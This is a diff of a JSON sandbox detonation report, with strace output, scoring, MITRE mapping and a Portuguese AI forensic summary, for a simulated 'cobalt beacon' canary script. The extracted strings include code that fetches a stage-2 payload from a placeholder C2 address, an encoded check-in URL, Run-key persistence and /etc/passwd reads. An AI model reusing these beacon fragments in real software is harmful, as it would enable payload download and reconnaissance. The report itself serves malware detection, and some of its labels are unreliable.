+      "31    1797423411.279354 openat(AT_FDCWD, \"/usr/lib/python3/dist-packages/_distutils_hack/__pycache__/__init__.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.279753 openat(AT_FDCWD, \"/usr/lib/python3.14/dist-packages\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
+      "31    1797423411.280081 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/sitecustomize.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.280502 openat(AT_FDCWD, \"/usr/lib/python3.14/dist-packages\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
+      "31    1797423411.280920 openat(AT_FDCWD, \"/sandbox/run/cobalt_beacon_simulator.py\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.281363 openat(AT_FDCWD, \"/sandbox/run/cobalt_beacon_simulator.py\", O_RDONLY) = 3",
+      "31    1797423411.282000 openat(AT_FDCWD, \"/sandbox/run\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
+      "31    1797423411.282406 openat(AT_FDCWD, \"/usr/lib/python3.14/urllib/__pycache__/__init__.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.282701 openat(AT_FDCWD, \"/usr/lib/python3.14/urllib\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
+      "31    1797423411.282952 openat(AT_FDCWD, \"/usr/lib/python3.14/urllib/__pycache__/request.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.283822 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/base64.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.284273 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/struct.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.284819 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/bisect.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.285236 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/contextlib.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.285876 openat(AT_FDCWD, \"/usr/lib/python3.14/collections/__pycache__/__init__.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.286717 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/keyword.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.287140 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/operator.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.287734 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/reprlib.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.288720 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/functools.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.289320 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/types.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.290554 openat(AT_FDCWD, \"/usr/lib/python3.14/email/__pycache__/__init__.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.290953 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/hashlib.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.291344 openat(AT_FDCWD, \"/usr/lib/python3.14/lib-dynload/_hashlib.cpython-314-x86_64-linux-gnu.so\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.291580 openat(AT_FDCWD, \"/etc/ld.so.cache\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.291703 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libcrypto.so.3\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.291977 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libzstd.so.1\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.294039 openat(AT_FDCWD, \"/usr/lib/ssl/openssl.cnf\", O_RDONLY) = 3",
+      "31    1797423411.294227 openat(AT_FDCWD, \"/etc/ssl/kali.cnf\", O_RDONLY) = 4",
+      "31    1797423411.294731 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/ossl-modules/legacy.so\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.295782 openat(AT_FDCWD, \"/usr/lib/python3.14/http/__pycache__/__init__.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.296232 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/enum.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.298511 openat(AT_FDCWD, \"/usr/lib/python3.14/http\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
+      "31    1797423411.298768 openat(AT_FDCWD, \"/usr/lib/python3.14/http/__pycache__/client.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.299549 openat(AT_FDCWD, \"/usr/lib/python3.14/email\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
+      "31    1797423411.299817 openat(AT_FDCWD, \"/usr/lib/python3.14/email/__pycache__/parser.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.300391 openat(AT_FDCWD, \"/usr/lib/python3.14/email/__pycache__/feedparser.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.300924 openat(AT_FDCWD, \"/usr/lib/python3.14/re/__pycache__/__init__.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.301284 openat(AT_FDCWD, \"/usr/lib/python3.14/re\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3",
+      "31    1797423411.301516 openat(AT_FDCWD, \"/usr/lib/python3.14/re/__pycache__/_compiler.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.302016 openat(AT_FDCWD, \"/usr/lib/python3.14/re/__pycache__/_parser.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.302521 openat(AT_FDCWD, \"/usr/lib/python3.14/re/__pycache__/_constants.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.303153 openat(AT_FDCWD, \"/usr/lib/python3.14/re/__pycache__/_casefix.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.303828 openat(AT_FDCWD, \"/usr/lib/python3.14/__pycache__/copyreg.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.304226 openat(AT_FDCWD, \"/usr/lib/python3.14/email/__pycache__/errors.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3",
+      "31    1797423411.304921 openat(AT_FDCWD, \"/usr/lib/python3.14/email/__pycache__/_policybase.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3"
     ],
-    "console_output": "================================================================================\n  ANY.RUN + REA UNIVERSAL DETONATION SANDBOX — LIVE SESSION RECORDER\n================================================================================\n[*] Artifact   : cobalt_beacon_simulator.py\n[*] Target OS  : Linux / POSIX Scripting\n[*] Family     : Executable Script\n[*] Magic      : Python script, ASCII text executable\n[*] REA Engine : capture-process (REA v6.7.0)\n================================================================================\n\n[PHASE 1/4] REA STATIC & BINARY RECONSTRUCTION...\n -> Executed REA tools: 0\n -> Extracted Capabilities: /etc/passwd\n -> Network IOCs found: 1 URLs, 1 IPs\n\n[PHASE 2/4] ENVIRONMENT PREPARATION & INSTALLER / RUNTIME HOOKS...\n -> Detonating script under strace + python3 sandbox...\n[*] Starting Stage-1 Beacon Simulator...\n[*] Checking system identity: Linux sandbox-vm-01 6.12.0-generic x86_64\n[*] Probing target C2 endpoint: http://198.51.100.200:8443/stage2/beacon.bin\n[*] Checking /etc/passwd and local environment variables...\n -> Sandbox Host: anyrun-sandbox-node01 (Isolated Network Namespace)\n[+] Simulation complete (Safe Canary Sample).\n -> Captured Syscalls Summary:\n28383 execve(\"/usr/bin/python3\", [\"python3\", \"/sandbox/target\"...], 0x7ffe35555c30 /* 26 vars */) = 0\n28383 openat(AT_FDCWD, \"/etc/ld.so.cache\", O_RDONLY|O_CLOEXEC) = 3\n28383 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libm.so.6\", O_RDONLY|O_CLOEXEC) = 3\n28383 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libz.so.1\", O_RDONLY|O_CLOEXEC) = 3\n28383 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libexpat.so.1\", O_RDONLY|O_CLOEXEC) = 3\n28383 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libc.so.6\", O_RDONLY|O_CLOEXEC) = 3\n28383 openat(AT_FDCWD, \"/usr/lib/locale/locale-archive\", O_RDONLY|O_CLOEXEC) = 3\n28383 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/gconv/gconv-modules.cache\", O_RDONLY|O_CLOEXEC) = 3\n28383 openat(AT_FDCWD, \"/proc/self/maps\", O_RDONLY|O_CLOEXEC) = 3\n28383 openat(AT_FDCWD, \"/usr/pyvenv.cfg\", O_RDONLY) = -1 ENOENT (No such file or directory)\n28383 openat(AT_FDCWD, \"/usr/bin/pyvenv.cfg\", O_RDONLY) = -1 ENOENT (No such file or directory)\n28383 openat(AT_FDCWD, \"/usr/bin/python3._pth\", O_RDONLY) = -1 ENOENT (No such file or directory)\n28383 openat(AT_FDCWD, \"/usr/bin/python3.14._pth\", O_RDONLY) = -1 ENOENT (No such file or directory)\n28383 openat(AT_FDCWD, \"/usr/bin/pybuilddir.txt\", O_RDONLY) = -1 ENOENT (No such file or directory)\n28383 openat(AT_FDCWD, \"/etc/localtime\", O_RDONLY|O_CLOEXEC) = 3\n28383 openat(AT_FDCWD, \"/usr/lib/python3.14\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3\n28383 openat(AT_FDCWD, \"/usr/lib/python3.14/encodings/__pycache__/__init__.cpython-314.pyc\", O_RDONLY|O_CLOEXEC) = 3\n28383 openat(AT_FDCWD, \"/usr/lib/python3.14/encodings\", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 3\n\n[PHASE 3/4] NETWORK & FILESYSTEM BEHAVIORAL CORRELATION...\n -> Checking process tree, file descriptors, and socket states...\n[PHASE 4/4] GENERATING REA EVIDENCE BUNDLE & AI THREAT VERDICT...\n -> Session recording finalized successfully.\n"
+    "console_output": "================================================================================\n  tartarus-node01 TARTARUS — AIR-GAPPED MALWARE DETONATION & FAKENET SANDBOX\n================================================================================\n[*] Artifact   : cobalt_beacon_simulator.py\n[*] Target OS  : Linux / POSIX Scripting\n[*] Family     : Executable Script\n[*] Containment: Ephemeral Air-Gapped Container (--network none + FakeNet-NG)\n[*] Workflow   : capture-process (Tartarus Engine v2.1)\n================================================================================\n\n[PHASE 1/4] TARTARUS STATIC & BINARY RECONSTRUCTION...\n -> Executed Static Inspectors: 1\n -> Extracted Capabilities: /etc/passwd\n -> Network IOCs routed to FakeNet: 1 URLs, 4 Domains, 1 IPs\n\n[PHASE 2/4] CONTAINED EXECUTION, STRACE AUDIT & FAKENET SINKHOLE...\n[*] Air-Gapped Container (--network none) + FakeNet-NG Active on ports: 80,443,1337,4444,8080,8443,9001\n[*] Executing target inside isolated container namespace...\n[*] Starting Stage-1 Beacon Simulator inside Air-Gapped FakeNet...\n[*] Checking /etc/passwd and local environment variables...\n -> Sandbox Host: tartarus-node01 (Isolated Air-Gapped Namespace)\n[+] FakeNet C2 Response captured: {\"status\":\"ok\",\"stage\":\"tartarus_fakenet_sinkhole\",\"code\":200}\n[+] Simulation complete (Safe Canary Sample).\n -> Captured Kernel Syscalls (strace -f -ttt):\n31    1797423411.257789 execve(\"/usr/bin/python3\", [\"python3\", \"/sandbox/run/cobalt_beacon_simulator.py\"], 0x7ffe6d91dfd8 /* 8 vars */) = 0\n31    1797423411.258292 openat(AT_FDCWD, \"/etc/ld.so.cache\", O_RDONLY|O_CLOEXEC) = 3\n31    1797423411.258429 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libm.so.6\", O_RDONLY|O_CLOEXEC) = 3\n31    1797423411.258667 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libz.so.1\", O_RDONLY|O_CLOEXEC) = 3\n31    1797423411.258906 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libexpat.so.1\", O_RDONLY|O_CLOEXEC) = 3\n31    1797423411.259142 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/libc.so.6\", O_RDONLY|O_CLOEXEC) = 3\n31    1797423411.260144 openat(AT_FDCWD, \"/usr/lib/locale/locale-archive\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)\n31    1797423411.260208 openat(AT_FDCWD, \"/usr/share/locale/locale.alias\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)\n31    1797423411.260256 openat(AT_FDCWD, \"/usr/lib/locale/C.UTF-8/LC_CTYPE\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)\n31    1797423411.260302 openat(AT_FDCWD, \"/usr/lib/locale/C.utf8/LC_CTYPE\", O_RDONLY|O_CLOEXEC) = 3\n31    1797423411.260425 openat(AT_FDCWD, \"/usr/lib/x86_64-linux-gnu/gconv/gconv-modules.cache\", O_RDONLY|O_CLOEXEC) = 3\n31    1797423411.260847 openat(AT_FDCWD, \"/proc/self/maps\", O_RDONLY|O_CLOEXEC) = 3\n31    1797423411.263799 openat(AT_FDCWD, \"/usr/pyvenv.cfg\", O_RDONLY) = -1 ENOENT (No such file or directory)\n31    1797423411.263859 openat(AT_FDCWD, \"/usr/bin/pyvenv.cfg\", O_RDONLY) = -1 ENOENT (No such file or directory)\n\n[PHASE 3/4] FAKENET-NG PCAP & DROPPED ARTIFACT CORRELATION...\n -> FakeNet Sinkhole Hits: 0 DNS, 1 HTTP, 1 TCP | PCAP: 1174 bytes\n -> Runtime Dropped Files Collected: 1 | Process Tree Roots: 1\n[PHASE 4/4] FINALIZING EVIDENCE BUNDLE, ZERO TRUST & AI THREAT VERDICT...\n -> Session recording & PCAP finalized successfully.\n"
   },
   "scoring": {
-    "threat_score": 70,
+    "threat_score": 100,
     "verdict": "MALICIOUS",
     "reasons": [
+      "Atribuição de Família de Malware (Tartarus KB): Cobalt Strike Beacon (Confiança: 65%).",
       "Referências diretas a arquivos críticos de credenciais ou persistência SSH.",
-      "Indicadores de rede embutidos: 1 URLs e 1 endereços IP (URLs: http://198.51.100.200:8443/stage2/beacon.bin | IPs: 198.51.100.200).",
-      "Chaves de Registro do Windows associadas a persistência ou configuração de sistema (1): HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater."
+      "Indicadores de rede roteáveis embutidos: 1 URLs e 1 endereços IP públicos (URLs: http://198.51.100.200:8443/stage2/beacon.bin | IPs: 198.51.100.200).",
+      "Chaves de Registro do Windows associadas a persistência ou configuração de sistema (1): HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater.",
+      "[FakeNet-NG PCAP] Capturadas 1 requisições HTTP ativas de C2 durante a detonação (GET 198.51.100.200:8443/stage2/beacon.bin).",
+      "[Runtime Dropper] O artefato gravou 1 arquivo(s) filho(s) no disco durante a detonação."
     ],
     "mitre_attack": [
       {
         "id": "T1003",
         "tactic": "Credential Access",
-        "name": "OS Credential Dumping"
+        "name": "OS Credential Dumping",
+        "source": "heuristic"
       },
       {
         "id": "T1071",
         "tactic": "Command and Control",
-        "name": "Application Layer Protocol"
+        "name": "Application Layer Protocol",
+        "source": "heuristic"
       },
       {
         "id": "T1547.001",
         "tactic": "Persistence",
-        "name": "Registry Run Keys / Startup Folder"
+        "name": "Registry Run Keys / Startup Folder",
+        "source": "heuristic"
       }
     ]
   },
+  "analyst_notes": [],
+  "function_triage": {},
   "ai_report": {
-    "provider": "ollama + rea-forensic-engine",
-    "model": "qwen3-hermes:latest",
-    "markdown": "# Relatório Técnico Forense — `cobalt_beacon_simulator.py`\n\n## 1. Resumo Executivo e Veredito\nO artefato **`cobalt_beacon_simulator.py`** (família *Executable Script*, voltado para **Linux / POSIX Scripting**) foi submetido ao pipeline completo de engenharia reversa estática (**REA Engine v6.7.0**) e detonação comportamental dinâmica em ambiente isolado.\n\n- **Veredito Final**: **MALICIOUS** (Threat Score: **70/100**)\n- **Assinatura Mágica (`file`)**: `Python script, ASCII text executable`\n- **MIME Type**: `text/x-script.python`\n- **Tamanho Exato**: `667 bytes`\n- **Hash SHA-256**: `6af86b7c66707dd82d489994b231a7f0328d57d234f75506574d8768c706bbd8`\n\n### Justificativa Técnica do Veredito\n- Referências diretas a arquivos críticos de credenciais ou persistência SSH.\n- Indicadores de rede embutidos: 1 URLs e 1 endereços IP (URLs: http://198.51.100.200:8443/stage2/beacon.bin | IPs: 198.51.100.200).\n- Chaves de Registro do Windows associadas a persistência ou configuração de sistema (1): HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater.\n- **URLs Identificadas para Validação Manual (1)**: `http://198.51.100.200:8443/stage2/beacon.bin`\n- **Endereços IP Identificados para Validação Manual (1)**: `198.51.100.200`\n- **Chaves de Registro Identificadas (1)**: `HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater`\n\n## 2. Análise Estática Profunda (REA Engine)\n- **Entropia de Shannon**: `5.4185 bits/byte` — Baixa a moderada (típica de scripts em texto claro, código-fonte ou binários nativos sem compressão/ofuscação).\n- **Suspeita de Packer / Criptografia**: `NÃO (Estrutura aberta/padrão)`\n- **Workflow REA Acionado**: `capture-process`\n- **Ferramentas Executadas**: `rea:static-inspector`\n\n### Capacidades de Sistema e Primitivas Identificadas\n- **`/etc/passwd`**: Enumeração de contas de usuários locais do sistema POSIX.\n\n### Strings e Comandos Notáveis Extraídos\n- `import os, sys, time, socket, hashlib`\n- `C2_URL = \"http://198.51.100.200:8443/stage2/beacon.bin\"`\n- `REG_PERSIST = \"HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater\"`\n- `print(\"[*] Starting Stage-1 Beacon Simulator...\")`\n- `print(\"[*] Checking /etc/passwd and local environment variables...\")`\n- `#!/usr/bin/env python3`\n- `# Simulated C2 Beacon & Discovery Sample for ANY.RUN REA Sandbox Testing`\n- `print(\"[*] Checking system identity: Linux sandbox-vm-01 6.12.0-generic x86_64\")`\n- `print(\"[*] Probing target C2 endpoint:\", C2_URL)`\n- `print(\" -> Sandbox Host: anyrun-sandbox-node01 (Isolated Network Namespace)\")`\n- `time.sleep(1)`\n- `print(\"[+] Simulation complete (Safe Canary Sample).\")`\n\n## 3. Comportamento na Detonação Dinâmica e Sessão Visual\n- **Vídeo da Detonação Gravado**: `session_recording.mp4` (`1,204,912 bytes (1.15 MB)`)\n- **Captura de Tela (Keyframe)**: `session_keyframe.png`\n- **Conexões de Rede Externas (C2) — `1 URLs` e `1 IPs externos`**:\n  - **URLs**: `http://198.51.100.200:8443/stage2/beacon.bin`\n  - **IPs**: `198.51.100.200`\n- **Chaves de Registro Monitoradas (`1 chaves`)**: `HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater`\n\n## 4. Mapeamento Tático MITRE ATT&CK\n\n| ID Técnica | Tática (Tactic) | Nome da Técnica |\n|---|---|---|\n| `T1003` | Credential Access | OS Credential Dumping |\n| `T1071` | Command and Control | Application Layer Protocol |\n| `T1547.001` | Persistence | Registry Run Keys / Startup Folder |\n\n## 5. Recomendações de Resposta a Incidentes e Governança Zero Trust\n1. **Validação de Homologação (Application Allowlisting)**: Caso `cobalt_beacon_simulator.py` seja uma ferramenta ou script administrativo legítimo da equipe de TI/Suporte, cadastre uma política de permissão baseada exclusivamente no hash **SHA-256 (`6af86b7c66707dd82d489994b231a7f0328d57d234f75506574d8768c706bbd8`)** no **ThreatLocker Zero Trust Control Plane** para impedir adulterações futuras.\n2. **Monitoramento de Sub-Processos (EDR / Sysmon)**: Audite eventos de criação de processos filhos (Event ID 4688 / Sysmon Event ID 1) quando interpretadores (`powershell.exe`, `cmd.exe`, `/bin/bash`) forem invocados com parâmetros de elevação (`-Verb RunAs`) ou bypass (`-ExecutionPolicy Bypass`).\n3. **Bloqueio Preventivo (Se Não Reconhecido)**: Caso o artefato não pertença ao catálogo oficial de automação da organização, aplique bloqueio imediato do hash SHA-256 e utilize a regra YARA anexa neste relatório para varredura retroativa nos endpoints."
+    "provider": "ollama (deterministic-engine)",
+    "model": "deepseek-v4-heretic:9b",
+    "markdown": "# Relatório Técnico Forense — `cobalt_beacon_simulator.py`\n\n## 1. Resumo Executivo e Veredito\nO artefato **`cobalt_beacon_simulator.py`** (família *Executable Script*, voltado para **Linux / POSIX Scripting**) foi submetido ao pipeline completo de engenharia reversa estática e detonação comportamental dinâmica air-gapped da plataforma **tartarus-node01 Tartarus**.\n\n- **Veredito Final**: **MALICIOUS** (Threat Score: **100/100**)\n- **Assinatura Mágica (`file`)**: `Python script, ASCII text executable`\n- **MIME Type**: `text/x-script.python`\n- **Tamanho Exato**: `1018 bytes`\n- **Hash SHA-256**: `ceeea8b8a3b2b6e37cce2fc9cf35473201d435bb505f01a14df5a14c9e9f4634`\n\n### Justificativa Técnica do Veredito\n- Atribuição de Família de Malware (Tartarus KB): Cobalt Strike Beacon (Confiança: 65%).\n- Referências diretas a arquivos críticos de credenciais ou persistência SSH.\n- Indicadores de rede roteáveis embutidos: 1 URLs e 1 endereços IP públicos (URLs: http://198.51.100.200:8443/stage2/beacon.bin | IPs: 198.51.100.200).\n- Chaves de Registro do Windows associadas a persistência ou configuração de sistema (1): HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater.\n- [FakeNet-NG PCAP] Capturadas 1 requisições HTTP ativas de C2 durante a detonação (GET 198.51.100.200:8443/stage2/beacon.bin).\n- [Runtime Dropper] O artefato gravou 1 arquivo(s) filho(s) no disco durante a detonação.\n- **URLs Identificadas para Validação Manual (1)**: `http://198.51.100.200:8443/stage2/beacon.bin`\n- **Endereços IP Identificados para Validação Manual (1)**: `198.51.100.200`\n- **Chaves de Registro Identificadas (1)**: `HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater`\n\n## 2. Análise Estática Profunda (tartarus-node01 Tartarus)\n- **Entropia de Shannon**: `5.5899 bits/byte` — Moderada a alta (típica de executáveis compilados padrão com seções de código e recursos otimizados).\n- **Suspeita de Packer / Criptografia**: `NÃO (Estrutura aberta/padrão)`\n- **Workflow Acionado**: `capture-process`\n- **Ferramentas Executadas**: `rea:capture-process`\n\n### Capacidades de Sistema e Primitivas Identificadas\n- **`/etc/passwd`**: Enumeração de contas de usuários locais do sistema POSIX.\n\n### Strings e Comandos Notáveis Extraídos\n- `C2_URL = \"http://198.51.100.200:8443/stage2/beacon.bin\"`\n- `REG_PERSIST = \"HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater\"`\n- `print(\"[*] Starting Stage-1 Beacon Simulator inside Air-Gapped FakeNet...\")`\n- `print(\"[*] Checking /etc/passwd and local environment variables...\")`\n- `#!/usr/bin/env python3`\n- `# Simulated C2 Beacon, Dropper & Discovery Sample for tartarus-node01 Tartarus Sandbox Testing`\n- `import os, sys, time, urllib.request`\n- `ENCODED_CFG = \"aHR0cHM6Ly9jMi1iZWFjb24uZXZpbC1zaW11bGF0aW9uLmV4YW1wbGUvYXBpL3YxL2NoZWNraW4=\"`\n- `MUTEX_NAME = \"Global\\\\AsyncRAT_Canary_Mutex_01\"`\n- `print(\" -> Sandbox Host: tartarus-node01 (Isolated Air-Gapped Namespace)\")`\n- `with open(\"dropped_stage2_canary.cfg\", \"w\") as df:`\n- `df.write(\"C2_ACTIVE=1\\nBEACON_INTERVAL=15\\nTARGET=\" + C2_URL + \"\\n\")`\n- `resp = urllib.request.urlopen(C2_URL, timeout=2).read().decode()`\n- `print(\"[+] FakeNet C2 Response captured:\", resp[:80])`\n- `except Exception as e:`\n- `print(\"[*] C2 probe notice:\", e)`\n- `print(\"[+] Simulation complete (Safe Canary Sample).\")`\n\n## 3. Comportamento na Detonação Dinâmica e Sessão Visual\n- **Vídeo da Detonação Gravado**: `session_recording.mp4` (`1,591,739 bytes (1.52 MB)`)\n- **Captura de Tela (Keyframe)**: `session_keyframe.png`\n- **Conexões de Rede Externas (C2) — `1 URLs` e `1 IPs externos`**:\n  - **URLs**: `http://198.51.100.200:8443/stage2/beacon.bin`\n  - **IPs**: `198.51.100.200`\n- **Chaves de Registro Monitoradas (`1 chaves`)**: `HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater`\n\n## 4. Mapeamento Tático MITRE ATT&CK\n\n| ID Técnica | Tática (Tactic) | Nome da Técnica |\n|---|---|---|\n| `T1003` | Credential Access | OS Credential Dumping |\n| `T1071` | Command and Control | Application Layer Protocol |\n| `T1547.001` | Persistence | Registry Run Keys / Startup Folder |\n\n## 5. Recomendações de Resposta a Incidentes e Governança Zero Trust\n1. **Validação de Homologação (Application Allowlisting)**: Caso `cobalt_beacon_simulator.py` seja uma ferramenta ou script administrativo legítimo da equipe de TI/Suporte, cadastre uma política de permissão baseada exclusivamente no hash **SHA-256 (`ceeea8b8a3b2b6e37cce2fc9cf35473201d435bb505f01a14df5a14c9e9f4634`)** no **ThreatLocker Zero Trust Control Plane** para impedir adulterações futuras.\n2. **Monitoramento de Sub-Processos (EDR / Sysmon)**: Audite eventos de criação de processos filhos (Event ID 4688 / Sysmon Event ID 1) quando interpretadores (`powershell.exe`, `cmd.exe`, `/bin/bash`) forem invocados com parâmetros de elevação (`-Verb RunAs`) ou bypass (`-ExecutionPolicy Bypass`).\n3. **Bloqueio Preventivo (Se Não Reconhecido)**: Caso o artefato não pertença ao catálogo oficial de automação da organização, aplique bloqueio imediato do hash SHA-256 e utilize a regra YARA anexa neste relatório para varredura retroativa nos endpoints."
   },
   "pdf_report": "forensic_report.pdf"
 }
